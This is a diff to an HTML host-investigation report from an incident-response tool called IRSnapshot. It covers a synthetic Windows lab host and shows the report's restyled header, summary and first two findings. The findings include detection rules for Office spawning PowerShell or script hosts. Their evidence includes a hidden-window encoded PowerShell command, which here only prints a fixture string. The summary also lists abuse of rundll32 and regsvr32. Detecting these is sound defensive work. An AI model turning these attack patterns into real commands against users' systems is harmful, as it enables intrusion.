@@ -4,63 +4,259 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>IRSnapshot analyst report · 00000000-0000-0000-0000-0000000000c8</title>
+<title>Host investigation report · 00000000-0000-0000-0000-0000000000c8</title>
 <style>
-:root { color-scheme: light; --ink:#172b3a; --muted:#435b6e; --line:#c9d5de; --paper:#fff; --wash:#edf3f6; --accent:#005a70; }
-* { box-sizing:border-box; } body { margin:0; background:var(--wash); color:var(--ink); font:16px/1.55 system-ui,sans-serif; }
-a { color:var(--accent); text-underline-offset:.18em; } a:focus-visible,summary:focus-visible { outline:3px solid #b14b00; outline-offset:3px; }
-header,main,footer { max-width:1180px; margin:auto; padding:2rem; } header { padding-top:3rem; }
-.eyebrow { font-size:.78rem; font-weight:700; letter-spacing:.12em; text-transform:uppercase; color:var(--accent); }
-h1 { font-size:clamp(2rem,4vw,3.3rem); line-height:1.1; letter-spacing:-.04em; margin:.6rem 0 1rem; }
-h2 { font-size:1.45rem; margin:0 0 1.2rem; } h3 { font-size:1.1rem; } p { margin:.65rem 0; } .muted { color:var(--muted); }
-nav { display:flex; flex-wrap:wrap; gap:.6rem 1.2rem; margin-top:1.5rem; } main { padding-top:0; }
-section { background:var(--paper); border-top:3px solid var(--accent); padding:1.7rem; margin-bottom:1.5rem; scroll-margin-top:1rem; }
-.counts { display:flex; flex-wrap:wrap; gap:1rem 2rem; margin:1rem 0; } .counts strong { display:block; font-size:1.65rem; }
-.status { display:inline-block; padding:.18rem .55rem; border:1px solid var(--line); border-radius:.2rem; font-weight:700; }
-.partial,.incomplete { color:#7c3100; background:#fff0df; } .complete { color:#174c32; background:#eaf6ed; }
-.critical,.high { color:#8a1720; background:#ffedf0; } .medium { color:#754100; background:#fff1d9; } .low,.informational { color:#174b68; background:#eaf3ff; }
-.table-wrap { overflow-x:auto; } table { width:100%; border-collapse:collapse; font-size:.92rem; } caption { text-align:left; font-weight:700; margin-bottom:.7rem; }
-.coverage-table { min-width:650px; table-layout:fixed; } .coverage-table col:nth-child(1) { width:11rem; } .coverage-table col:nth-child(2) { width:6rem; } .coverage-table col:nth-child(3),.coverage-table col:nth-child(5) { width:4rem; }
-.coverage-table th,.coverage-table td:nth-child(2),.coverage-table td:nth-child(3),.coverage-table td:nth-child(5) { white-space:nowrap; }
-.network-table { min-width:800px; table-layout:fixed; } .network-table col:nth-child(1) { width:8rem; } .network-table col:nth-child(2) { width:32%; } .network-table col:nth-child(3) { width:10rem; } .network-table th,.compact { white-space:nowrap; }
-th,td { text-align:left; vertical-align:top; border-bottom:1px solid var(--line); padding:.7rem .55rem; overflow-wrap:anywhere; } th { background:var(--wash); }
-code,pre { font: .86rem/1.5 ui-monospace,monospace; white-space:pre-wrap; overflow-wrap:anywhere; word-break:break-word; } pre { padding:1rem; background:#f2f5f7; border:1px solid var(--line); }
-dl { display:grid; grid-template-columns:minmax(9rem,1fr) 3fr; gap:.35rem 1rem; } dt { font-weight:600; } dd { margin:0; overflow-wrap:anywhere; }
-article { border:1px solid var(--line); border-left:4px solid var(--accent); padding:1.15rem; margin:1rem 0; overflow-wrap:anywhere; }
-article h3 { margin:.6rem 0; } details { border-bottom:1px solid var(--line); padding:.7rem 0; } summary { cursor:pointer; font-weight:600; overflow-wrap:anywhere; }
-.note { border-left:3px solid #7892a3; padding:.6rem 1rem; background:#f2f6f8; } .depth { color:var(--muted); display:block; font-size:.8rem; }
-@media(max-width:640px) { header,main,footer { padding:1rem; } section { padding:1rem; } dl { grid-template-columns:1fr; } dd { margin-bottom:.5rem; } }
-@media print { .table-wrap { overflow:visible; } .coverage-table,.network-table { min-width:0; table-layout:auto; } .coverage-table th,.coverage-table td,.network-table th,.compact { white-space:normal; } body { background:white; font-size:10pt; } header,main,footer { padding:.4rem; max-width:none; } nav { display:none; } section { border-top:1px solid #435b6e; padding:.6rem 0; } article { break-inside:avoid; } th { background:white; } a { color:inherit; } details { break-inside:auto; } }
+:root { color-scheme:light; --ink:#1a1f26; --muted:#4a5460; --line:#cdd3db; --fill:#eef1f5; --navy:#1b365d; --link:#1d4a86; }
+* { box-sizing:border-box; } html { background:#fff; } body { margin:0 auto; max-width:53rem; padding:2.6rem 3rem 4rem; color:var(--ink); font:15px/1.55 Arial,"Helvetica Neue",Helvetica,sans-serif; }
+a { color:var(--link); text-decoration-thickness:1px; text-underline-offset:.16em; } a:focus-visible,summary:focus-visible { outline:3px solid #b14b00; outline-offset:2px; } ::selection { background:#ccd9ec; }
+.identity { display:flex; justify-content:space-between; align-items:baseline; gap:1rem; padding-bottom:.55rem; border-bottom:3px solid var(--navy); color:var(--muted); font-size:.93rem; } .identity strong { color:var(--navy); font-size:1.13rem; font-weight:700; }
+h1,h2 { color:var(--navy); font-family:"Palatino Linotype",Palatino,serif; font-weight:700; } h1 { margin:2rem 0 .3rem; font-size:2.2rem; line-height:1.15; } .host { margin:0 0 1.7rem; font-size:1.27rem; line-height:1.3; }
+h2 { margin:0 0 .9rem; font-size:1.5rem; line-height:1.3; } section { padding-top:2.6rem; }
+h3 { margin:1.6rem 0 .5rem; color:var(--navy); font-size:1.1rem; line-height:1.35; font-weight:700; } h4 { margin:1.4rem 0 .4rem; color:var(--navy); font-size:1rem; line-height:1.35; font-weight:700; overflow-wrap:anywhere; } p { margin:.6rem 0; max-width:46rem; } .muted { color:var(--muted); } .small { font-size:.9rem; } ul,ol { margin:.5rem 0; padding-left:1.5rem; } li + li { margin-top:.25rem; } .lead { font-size:1.07rem; }
+table { width:100%; border-collapse:collapse; margin:1.3rem 0; font-size:.93rem; line-height:1.45; border-top:1.5px solid var(--navy); border-bottom:1.5px solid var(--navy); font-variant-numeric:tabular-nums; } caption { text-align:left; padding-bottom:.45rem; font-weight:700; } th,td { padding:.42rem .65rem; text-align:left; vertical-align:top; border-bottom:1px solid var(--line); overflow-wrap:anywhere; font-weight:400; } thead th { border-bottom:1px solid var(--navy); font-weight:700; vertical-align:bottom; } td > p { margin:0; } td > p + p { margin-top:.35rem; } .num { text-align:right; }
+.record th { width:11.5rem; background:var(--fill); font-weight:600; } .tally th,.tally td { text-align:center; } .tally th:first-child,.tally td:first-child { text-align:left; } .tally td + td { font-size:1.07rem; } .tally .some { font-weight:700; } .tally .total { background:var(--fill); }
+.notice { margin:1.2rem 0 0; font-size:.93rem; } .notice strong { color:var(--navy); }
+.sev { font-weight:700; text-transform:capitalize; white-space:nowrap; } .sev::before { content:""; display:inline-block; width:0; height:0; border:.29rem solid currentColor; margin-right:.45rem; vertical-align:.06em; }
+.critical { color:#6e0f1a; } .high { color:#a3201d; } .medium { color:#8a4b00; } .low { color:#2f5573; } .informational { color:#56606b; } .warn { color:#7c3100; font-weight:700; } .value { white-space:pre-wrap; }
+.contents { margin-top:1.8rem; font-size:.93rem; } .contents h2 { margin-bottom:.5rem; font-size:1.2rem; } .contents > div { display:grid; grid-template-columns:12rem minmax(0,1fr); gap:0 1.5rem; border-top:1.5px solid var(--navy); border-bottom:1.5px solid var(--navy); padding:.7rem 0 .8rem; } .contents h3 { margin:0 0 .25rem; font-size:.93rem; } .contents ol { margin:0; padding-left:1.4rem; } .contents ol.letters { list-style:upper-alpha; columns:2; column-gap:1.5rem; } .contents li { margin:0; line-height:1.75; break-inside:avoid; } .contents a { color:inherit; text-decoration-color:#a9b3bf; } .contents a:hover { text-decoration-color:currentColor; }
+.list { border-top:1.5px solid var(--navy); border-bottom:1.5px solid var(--navy); } .list-head,.finding > summary { display:grid; grid-template-columns:2.2rem 7.2rem minmax(0,1fr) 4.9rem 3.4rem; gap:.1rem .8rem; padding:.55rem .65rem; align-items:baseline; } .list-head { font-size:.93rem; font-weight:700; border-bottom:1px solid var(--navy); padding-block:.42rem; }
+.finding { border-bottom:1px solid var(--line); padding:0; } .finding:last-child { border-bottom:0; } .finding > summary { list-style:none; font-weight:400; } .finding > summary::-webkit-details-marker { display:none; } .finding > summary:hover { background:#f6f8fa; } .finding[open] > summary { background:var(--fill); } .finding > summary::after { content:"Details"; color:var(--link); font-size:.9rem; text-decoration:underline; text-decoration-thickness:1px; text-underline-offset:.16em; text-align:right; } .finding[open] > summary::after { content:"Close"; }
+.finding h3 { margin:0; color:var(--ink); font-size:1rem; line-height:1.4; } .subject { display:block; color:var(--muted); font-size:.86rem; font-weight:400; line-height:1.5; } .rule { color:var(--muted); font-size:.9rem; white-space:nowrap; } .number { font-variant-numeric:tabular-nums; }
+article { margin:1rem 0; overflow-wrap:anywhere; } .finding > article { margin:0; padding:.4rem .65rem 1.6rem 3.65rem; scroll-margin-top:6rem; } #raw pre { scroll-margin-top:4rem; } .finding h4:first-child { margin-top:.7rem; } .finding p { margin-top:0; } .technical { margin-top:1rem; border:0; padding:0; } .technical > summary { color:var(--link); font-weight:400; font-size:.93rem; width:fit-content; } .technical table { margin:.6rem 0; font-size:.85rem; table-layout:fixed; } .technical th:first-child { width:32%; } .technical th:last-child { width:30%; }
+dl { display:grid; grid-template-columns:11.5rem minmax(0,1fr); margin:0 0 1.2rem; font-size:.93rem; line-height:1.45; border-top:1.5px solid var(--navy); border-bottom:1.5px solid var(--navy); } dt,dd { margin:0; padding:.42rem .65rem; border-top:1px solid var(--line); overflow-wrap:anywhere; } dt { background:var(--fill); font-weight:600; } dl > dt:first-child,dl > dt:first-child + dd { border-top:0; } .finding dl { grid-template-columns:9.5rem minmax(0,1fr); }
+.table-wrap { overflow-x:auto; } .coverage-table { min-width:600px; table-layout:fixed; } .coverage-table col:nth-child(1) { width:9.2rem; } .coverage-table col:nth-child(2) { width:5.8rem; } .coverage-table col:nth-child(3),.coverage-table col:nth-child(4) { width:4.9rem; } .coverage-table tbody th { font-weight:600; } .time,.anc { min-width:560px; table-layout:fixed; } .time th:nth-child(1) { width:10.4rem; } .time th:nth-child(2) { width:5.7rem; } .time th:nth-child(3) { width:9.4rem; } .anc th:nth-child(2) { width:6.5rem; } .anc th:nth-child(3) { width:8.5rem; } .anc th:nth-child(4) { width:32%; } .network-table { min-width:640px; table-layout:fixed; } .network-table col:nth-child(1) { width:6.5rem; } .network-table col:nth-child(2) { width:34%; } .network-table col:nth-child(3) { width:9.5rem; }
+a,code { unicode-bidi:isolate; } code,pre { font:.85em/1.5 Consolas,Menlo,ui-monospace,monospace; white-space:pre-wrap; overflow-wrap:anywhere; word-break:break-word; } pre { margin:.4rem 0 .6rem; padding:.55rem .8rem; border:1px solid var(--line); background:#fafbfc; font-size:.86rem; }
+.file h4 { margin:0 0 .4rem; } .file h4 code { font-weight:700; color:var(--ink); } .file dl { margin-bottom:.4rem; } details { border-bottom:1px solid var(--line); padding:.5rem 0; } summary { cursor:pointer; font-weight:600; overflow-wrap:anywhere; } .depth { color:var(--muted); display:block; font-size:.86rem; } .paper { display:none; } .line { display:block; } .line + .line { margin-top:.35rem; }
+.end { margin-top:3rem; padding-top:.8rem; border-top:3px solid var(--navy); text-align:center; color:var(--muted); font-size:.93rem; }
+@media(max-width:640px) { body { padding:1.2rem 1.1rem 2.5rem; } .identity { flex-wrap:wrap; gap:0 1rem; } h1 { margin-top:1.5rem; font-size:1.85rem; } .record th { width:7.4rem; } .contents > div,.finding dl,dl { grid-template-columns:minmax(0,1fr); } .contents ol.letters { columns:1; } .contents > div > div + div { margin-top:.9rem; } dd { border-top:0; } .tally { font-size:.8rem; } .tally th,.tally td { padding-inline:.2rem; } .tally .full { display:none; } .list-head { display:none; } .finding > summary { grid-template-columns:2rem minmax(0,1fr) auto auto; } .finding > summary h3 { grid-column:1/-1; grid-row:2; } .finding > article { padding-left:.65rem; scroll-margin-top:8rem; } #raw pre { scroll-margin-top:6rem; } }
+@media(max-width:640px) { .stack,.stack tbody,.stack tr,.stack td,.stack tbody th { display:block; min-width:0; width:auto; text-align:left; } .stack thead,.stack colgroup { display:none; } .stack caption { display:block; } .stack tr { border-bottom:1px solid var(--line); padding:.45rem 0; } .stack tbody th,.stack td { border:0; padding:.15rem 0; background:none; } .stack td { display:grid; grid-template-columns:7rem minmax(0,1fr); } .stack td::before { content:attr(data-label); font-weight:600; color:var(--muted); grid-row:1/99; } .stack td > * { grid-column:2; } .stack td > br { display:none; } .stack td[colspan] { display:block; } }
+@media(min-width:641px) { .tally .short { display:none; } }
+@page { margin:22mm 19mm 20mm; @top-left { content:"Host Investigation Report"; font:8.5pt Arial,"Helvetica Neue",Helvetica,sans-serif; color:#4a5460; border-bottom:.75pt solid #1b365d; vertical-align:bottom; padding-bottom:2mm; margin-bottom:5mm; } @top-center { content:""; border-bottom:.75pt solid #1b365d; margin-bottom:5mm; } @top-right { content:"Snapshot 00000000-0000-0000-0000-0000000000c8"; font:8.5pt Arial,"Helvetica Neue",Helvetica,sans-serif; color:#4a5460; border-bottom:.75pt solid #1b365d; vertical-align:bottom; padding-bottom:2mm; margin-bottom:5mm; } @bottom-left { content:"IRSnapshot"; font:8.5pt Arial,"Helvetica Neue",Helvetica,sans-serif; color:#4a5460; } @bottom-right { content:"Page " counter(page) " of " counter(pages); font:8.5pt Arial,"Helvetica Neue",Helvetica,sans-serif; color:#4a5460; } }
+@page :first { margin-top:16mm; @top-left { content:none; border:0; } @top-center { content:none; border:0; } @top-right { content:none; border:0; } }
+@media print { html { font-size:10.5pt; } body { max-width:none; padding:0; font-size:10pt; } h1 { font-size:22pt; } h2 { font-size:15pt; } dt,.record th,.tally .total { print-color-adjust:exact; -webkit-print-color-adjust:exact; } h2,h3,h4,caption,thead,.finding > summary,.list-head { break-after:avoid; } tr,dt,dd,li,pre,.actions,.finding > summary,.finding h3 { break-inside:avoid; } .context,.end,.finding article > h4:first-child { break-before:avoid; } .context { break-inside:avoid; } .end { margin-top:1.2rem; } #raw h3 { margin:.5rem 0; } p { orphans:3; widows:3; } section { padding-top:1.7rem; } .record,.tally,.finding dl,#system dl,#defender dl,#issues dl,.contents { break-inside:avoid; } .long,dt:has(+ .long),.finding dl:has(.long) { break-inside:auto; } #raw details { display:none; } .contents { margin-top:1.3rem; } .finding::details-content { content-visibility:visible; block-size:auto; } .finding > summary { background:none !important; } .finding > summary::after,.technical,.screen { display:none; } .paper { display:block; } span.paper { display:inline; } details:not(.finding) > summary { list-style:none; } section:not(#raw) details:not(.finding):not([open]) > summary::after { content:" (in the HTML report)"; font-weight:400; color:var(--muted); } .finding { border-bottom-color:#8b97a5; } .table-wrap { overflow:visible; } .coverage-table,.network-table { min-width:0; } a { color:inherit; text-decoration:none; } @supports selector(::details-content) { span.unopened { display:none; } } }
 </style>
 </head>
 <body>
-<header>
-<div class="eyebrow">IRSnapshot · Local incident response</div>
-<h1>Analyst investigation report</h1>
-<p>EXAMPLE-REVIEW-LAB · <code>00000000-0000-0000-0000-0000000000c8</code></p>
-<p class="muted">Captured 2026-09-17T14:05:00Z (UTC) — 2026-09-17T14:05:10Z (UTC)<br>Capture tool 0.3.0 · Snapshot schema 1.0 · Analysis schema 1.1 · Ruleset 1.1.0</p>
-<nav aria-label="Report sections">
-<a href="#summary">Summary</a><a href="#system">System</a><a href="#findings">Findings</a><a href="#ancestry">Process ancestry</a><a href="#processes">Referenced processes</a><a href="#network">Network</a><a href="#persistence">Persistence</a><a href="#timeline">Timeline</a><a href="#issues">Issues</a><a href="#raw">Raw evidence</a>
-</nav>
+<header><div class="identity"><strong>IRSnapshot</strong><span>Snapshot 00000000-0000-0000-0000-0000000000c8</span></div>
+<h1>Host Investigation Report</h1><p class="host">EXAMPLE-REVIEW-LAB</p>
+<table class="record"><caption>Table 1. Report details</caption><tbody>
+<tr><th scope="row">Computer</th><td>EXAMPLE-REVIEW-LAB, Windows 11 (synthetic)</td></tr>
+<tr><th scope="row">Evidence collected</th><td>September 17, 2026, 14:05:00 to 14:05:10 UTC</td></tr>
+<tr><th scope="row">Collection account</th><td>EXAMPLE-LAB\ExampleUser, without administrator rights</td></tr>
+<tr><th scope="row">Tool versions</th><td>Collected with IRSnapshot <code>0.3.0</code>, analyzed with ruleset 1.2.0</td></tr></tbody></table>
+<p class="notice"><strong>Notice.</strong> This report was produced automatically. A finding identifies a condition that requires review. It is not proof of an attack. The report can contain user names, file paths and commands from this computer, so review it before sharing it.</p>
+<nav class="contents" aria-label="Contents"><h2>Contents</h2><div><div><h3>Report</h3><ol><li><a href="#summary">Summary</a></li><li><a href="#findings">Findings</a></li><li><a href="#coverage">Scope and limitations</a></li></ol></div><div><h3>Appendices</h3><ol class="letters"><li><a href="#system">System and identity</a></li><li><a href="#ancestry">Process relationships</a></li><li><a href="#processes">Processes in findings</a></li><li><a href="#network">Network connections</a></li><li><a href="#persistence">Startup items and services</a></li><li><a href="#defender">Microsoft Defender</a></li><li><a href="#files">Files</a></li><li><a href="#timeline">Event timeline</a></li><li><a href="#issues">Collection and analysis issues</a></li><li><a href="#raw">Source records</a></li></ol></div></div></nav>
 </header>
 <main>
-<section id="summary">
-<h2>Summary and collection coverage</h2>
-<p><span class="status complete">Investigation complete</span> · Analysis: <strong>Complete</strong></p>
-<p>Findings are review priorities from supported rules, not verdicts. Associations do not inherit severity.</p>
-<div class="counts"><div><strong>0</strong>critical findings</div><div><strong>5</strong>high findings</div><div><strong>6</strong>medium findings</div><div><strong>2</strong>low findings</div><div><strong>0</strong>informational findings</div></div>
+<div class="numbered">
+<section id="summary"><h2>1. Summary</h2>
+<p class="lead">The analysis identified <strong>13 findings</strong>: five High, six Medium and two Low. The most severe are:</p>
+<ul><li><a href="#finding-de00d72e-d9b0-5d29-8cd7-ebbbecee24a0">Office program started PowerShell</a>: <code>WINWORD.EXE started powershell.exe</code> (finding 2.1)</li><li><a href="#finding-d0a3d96b-4c7f-5044-bae5-60629b9f11cb">Office program started a script host</a>: <code>WINWORD.EXE started wscript.exe</code> (finding 2.2)</li><li><a href="#finding-e012b803-804d-5d47-8c0d-fab8f6cd0013">Rundll32 given JavaScript to run</a>: <code>rundll32.exe (PID 441)</code> (finding 2.3)</li><li><a href="#finding-732dcb11-4857-5f33-a8d4-367d7b77d400">Regsvr32 given a remote script</a>: <code>regsvr32.exe (PID 442)</code> (finding 2.4)</li><li><a href="#finding-087fc8b0-f6eb-5e91-ab72-1f2040a3ac3a">Service executable in a user-writable directory</a>: <code>ExampleService</code> (finding 2.5)</li></ul>
 
-<div class="table-wrap"><table class="coverage-table"><colgroup><col><col><col><col><col></colgroup><caption>Collection coverage</caption><thead><tr><th scope="col">Source</th><th scope="col">Status</th><th scope="col">Items</th><th scope="col">Scope and limits</th><th scope="col">Issues</th></tr></thead><tbody>
-<tr id="coverage-system"><th scope="row">system</th><td>ok</td><td>1</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr><tr id="coverage-processes"><th scope="row">processes</th><td>ok</td><td>10</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr><tr id="coverage-network"><th scope="row">network</th><td>ok</td><td>2</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr><tr id="coverage-users"><th scope="row">users</th><td>ok</td><td>1</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr><tr id="coverage-services"><th scope="row">services</th><td>ok</td><td>1</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr><tr id="coverage-scheduled_tasks"><th scope="row">scheduled_tasks</th><td>ok</td><td>1</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr><tr id="coverage-persistence"><th scope="row">persistence</th><td>ok</td><td>3</td><td><p>Invented review fixture only; not a live collection or a complete Windows inventory.</p></td><td>0</td></tr>
-</tbody></table></div>
-<p class="muted">Zero items means none captured within the recorded scope. Partial, failed, and skipped sources cannot establish absence.</p>
+<p>No evidence source failed, but program files were not checked, no files were compared with a known-malware list and Microsoft Defender was not checked, so findings may be missing. <a href="#coverage">Section 3</a> describes the scope and limits.</p>
+<table class="tally"><caption>Table 2. Findings by severity</caption><thead><tr><th scope="col">Severity</th><th scope="col"><span class="full">Critical</span><span class="short">Crit.</span></th><th scope="col"><span class="full">High</span><span class="short">High</span></th><th scope="col"><span class="full">Medium</span><span class="short">Med.</span></th><th scope="col"><span class="full">Low</span><span class="short">Low</span></th><th scope="col"><span class="full">Informational</span><span class="short">Info</span></th><th scope="col" class="total">Total</th></tr></thead><tbody><tr><td>Findings</td><td>0</td><td class="some high">5</td><td class="some medium">6</td><td class="some low">2</td><td>0</td><td class="total some">13</td></tr></tbody></table>
+<table class="record"><caption>Table 3. Check coverage</caption><tbody>
+<tr><th scope="row">Evidence sources</th><td>7 of 7 finished.</td></tr>
+<tr><th scope="row">Program files</th><td>Not checked. This snapshot was made before file checks existed. See <a href="#files">Appendix G</a>.</td></tr>
+<tr><th scope="row">Known-malware list</th><td>Not checked, no list was given.</td></tr>
+<tr><th scope="row">Microsoft Defender</th><td>Not checked. This snapshot was made before Defender checks existed. See <a href="#defender">Appendix F</a>.</td></tr>
+<tr><th scope="row">Detection rules</th><td>The rules ran without errors on the evidence that was read.</td></tr></tbody></table>
 </section>
-<section id="system"><h2>System and identity</h2>
+<section id="findings"><h2>2. Findings</h2>
+<p>Findings are listed from most to least severe.<span class="screen"> Select a finding to open its details.</span><span class="paper unopened"> This browser prints only the findings that were open.</span></p><div class="list"><div class="list-head" aria-hidden="true"><span>No.</span><span>Severity</span><span>Finding and affected item</span><span>Rule</span></div>
+<details class="finding"><summary><span class="number">2.1</span><span class="sev high">high</span><h3>Office program started PowerShell<code class="subject">WINWORD.EXE started powershell.exe</code></h3><span class="rule">IRS-P003</span></summary>
+<article id="finding-de00d72e-d9b0-5d29-8cd7-ebbbecee24a0"><h4>Description</h4><p>An Office program started PowerShell, according to the parent process and start times that Windows reported. Legitimate Office automation can do this. Office was recognized by file name only, so this does not verify the publisher or prove an attack.</p><p>MITRE ATT&amp;CK technique: T1059.001 PowerShell.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Ask the user which document was open and where it came from.</li><li>Read the PowerShell command line.</li><li>Review its child processes and connections.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Started by</dt><dd><code>C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</code></dd><dt>Program</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAFMAeQBuAHQAaABlAHQAaQBjACAAZgBpAHgAdAB1AHIAZQAgAG8AbgBsAHkAIgA= -WindowStyle Hidden</code></dd><dt>Link</dt><dd><span class="value">direct child of PID 410</span></dd><dt>Parent started</dt><dd><span class="value">2026-09-17 14:00:01 UTC</span></dd><dt>Program started</dt><dd><span class="value">2026-09-17 14:00:02 UTC</span></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Child processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></dd>
+<dt>Connections</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000003">TCP 127.0.0.1:50000, listening</a></dd></dl><p class="muted small context">Listed for context. These are not additional findings. Connections are matched by process ID, which does not prove who opened them.</p>
+<p class="paper small context">Process IDs: 410, 420. Finding ID: de00d72e-d9b0-5d29-8cd7-ebbbecee24a0. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>parent.created_at</code></td><td data-label="Meaning"><span>Captured parent creation time required for a temporally consistent tree link.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000582"><code>00000000-0000-0000-0000-000000000582</code></a></td></tr><tr><td data-label="Field"><code>parent.executable</code></td><td data-label="Meaning"><span>Captured parent identity used for case-insensitive basename matching.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000582"><code>00000000-0000-0000-0000-000000000582</code></a></td></tr><tr><td data-label="Field"><code>child.command_line</code></td><td data-label="Meaning"><span>Captured child argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>child.created_at</code></td><td data-label="Meaning"><span>Captured child creation time required for a temporally consistent tree link.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>child.executable</code></td><td data-label="Meaning"><span>Captured direct-child identity used for basename matching.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr><tr><td data-label="Field"><code>relationship</code></td><td data-label="Meaning"><span>The deterministic tree linked both collected records directly.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058c"><code>00000000-0000-0000-0000-00000000058c</code></a></td></tr></tbody></table></div>
+<div class="small">Records: <a href="#artifact-00000000-0000-0000-0000-000000000582">00000000-0000-0000-0000-000000000582</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058c">00000000-0000-0000-0000-00000000058c</a></div><p class="small">Process IDs: 410, 420<br>Finding ID: <code>de00d72e-d9b0-5d29-8cd7-ebbbecee24a0</code></p></details></article></details>
+<details class="finding"><summary><span class="number">2.2</span><span class="sev high">high</span><h3>Office program started a script host<code class="subject">WINWORD.EXE started wscript.exe</code></h3><span class="rule">IRS-P005</span></summary>
+<article id="finding-d0a3d96b-4c7f-5044-bae5-60629b9f11cb"><h4>Description</h4><p>An Office program started a Windows script host, according to the parent process and start times that Windows reported. Legitimate scripts are started this way too. Office was recognized by file name only, so this does not verify the publisher or show what the script does.</p><p>MITRE ATT&amp;CK technique: T1059 Command and Scripting Interpreter.</p>
+<h4>Recommended actions</h4><ol class="actions"><li>Ask which document was open.</li><li>Find the script path in the command line.</li><li>Review the script as text without running it.</li></ol>
+
+
+<h4>Evidence</h4>
+
+<dl><dt>Started by</dt><dd><code>C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</code></dd><dt>Program</dt><dd><code>C:\Windows\System32\wscript.exe</code></dd><dt>Command line</dt><dd><code>C:\Windows\System32\wscript.exe C:\IRSnapshotFixtures\example.vbs</code></dd><dt>Link</dt><dd><span class="value">direct child of PID 410</span></dd><dt>Parent started</dt><dd><span class="value">2026-09-17 14:00:01 UTC</span></dd><dt>Program started</dt><dd><span class="value">2026-09-17 14:00:04 UTC</span></dd></dl>
+<h4>Related records</h4><dl>
+<dt>Processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000582">WINWORD.EXE (PID 410)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058e">wscript.exe (PID 422)</a></dd><dt>Parent processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-000000000578">explorer.exe (PID 400)</a></dd><dt>Child processes</dt><dd><a href="#artifact-00000000-0000-0000-0000-00000000058c">powershell.exe (PID 420)</a>, <a href="#artifact-00000000-0000-0000-0000-00000000058d">cmd.exe (PID 421)</a></dd>
+</dl><p class="muted small context">Listed for context. These are not additional findings.</p>
+<p class="paper small context">Process IDs: 410, 422. Finding ID: d0a3d96b-4c7f-5044-bae5-60629b9f11cb. The HTML report also has the record references.</p>
+<details class="technical"><summary>Record references</summary><div class="table-wrap"><table class="stack"><thead><tr><th scope="col">Field</th><th scope="col">Meaning</th><th scope="col">Record</th></tr></thead><tbody><tr><td data-label="Field"><code>parent.created_at</code></td><td data-label="Meaning"><span>Captured parent creation time required for a temporally consistent tree link.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000582"><code>00000000-0000-0000-0000-000000000582</code></a></td></tr><tr><td data-label="Field"><code>parent.executable</code></td><td data-label="Meaning"><span>Captured parent identity used for case-insensitive basename matching.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-000000000582"><code>00000000-0000-0000-0000-000000000582</code></a></td></tr><tr><td data-label="Field"><code>child.command_line</code></td><td data-label="Meaning"><span>Captured child argv tokens preserved as evidence; no token was executed.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058e"><code>00000000-0000-0000-0000-00000000058e</code></a></td></tr><tr><td data-label="Field"><code>child.created_at</code></td><td data-label="Meaning"><span>Captured child creation time required for a temporally consistent tree link.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058e"><code>00000000-0000-0000-0000-00000000058e</code></a></td></tr><tr><td data-label="Field"><code>child.executable</code></td><td data-label="Meaning"><span>Captured direct-child identity used for basename matching.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058e"><code>00000000-0000-0000-0000-00000000058e</code></a></td></tr><tr><td data-label="Field"><code>relationship</code></td><td data-label="Meaning"><span>The deterministic tree linked both collected records directly.</span></td><td data-label="Record"><a href="#artifact-00000000-0000-0000-0000-00000000058e"><code>00000000-0000-0000-0000-00000000058e</code></a></td></tr></tbody></table></div>
